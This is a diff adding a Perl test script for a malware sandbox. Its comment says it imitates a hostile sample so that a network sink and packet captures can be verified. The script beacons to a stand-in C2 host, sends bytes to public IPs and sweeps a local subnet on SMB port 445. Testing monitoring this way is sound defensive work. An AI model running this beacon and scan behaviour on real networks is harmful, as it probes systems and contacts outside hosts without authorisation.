@@ -1,0 +1,19 @@
+#!/usr/bin/perl
+# A TEST PROGRAM, not an analysis tool: it behaves like a hostile sample
+# that phones home and scans the network, to check that the sink and the
+# packet captures see every attempt. Run with: run-one.sh x netprobe (NET=1).
+use strict; use warnings; use IO::Socket::INET; $| = 1;
+my $ip = gethostbyname("c2.evil-tracker.example") ? join(".", unpack("C4", gethostbyname("c2.evil-tracker.example"))) : "none";
+print "dns c2.evil-tracker.example -> $ip\n";
+if (my $s = IO::Socket::INET->new(PeerAddr => "c2.evil-tracker.example", PeerPort => 80, Timeout => 3)) {
+  print $s "GET /beacon?id=42 HTTP/1.1\r\nHost: c2.evil-tracker.example\r\n\r\n"; my $r = <$s>; print "http -> ", ($r // "nothing"); close $s;
+}
+if (my $s = IO::Socket::INET->new(PeerAddr => "8.8.8.8", PeerPort => 443, Timeout => 3)) {
+  print $s "\x16\x03\x01\x00\x05hello"; print "tls-ish bytes sent to 8.8.8.8:443\n"; close $s;
+}
+for my $h (2 .. 12) {   # a small SMB sweep of the local network
+  my $s = IO::Socket::INET->new(PeerAddr => "10.0.2.$h", PeerPort => 445, Timeout => 1);
+  print "10.0.2.$h:445 ", ($s ? "open" : "closed"), "\n"; close $s if $s;
+}
+my $u = IO::Socket::INET->new(PeerAddr => "1.2.3.4", PeerPort => 123, Proto => "udp");
+print $u "ntp?" if $u; print "udp to 1.2.3.4:123\n";
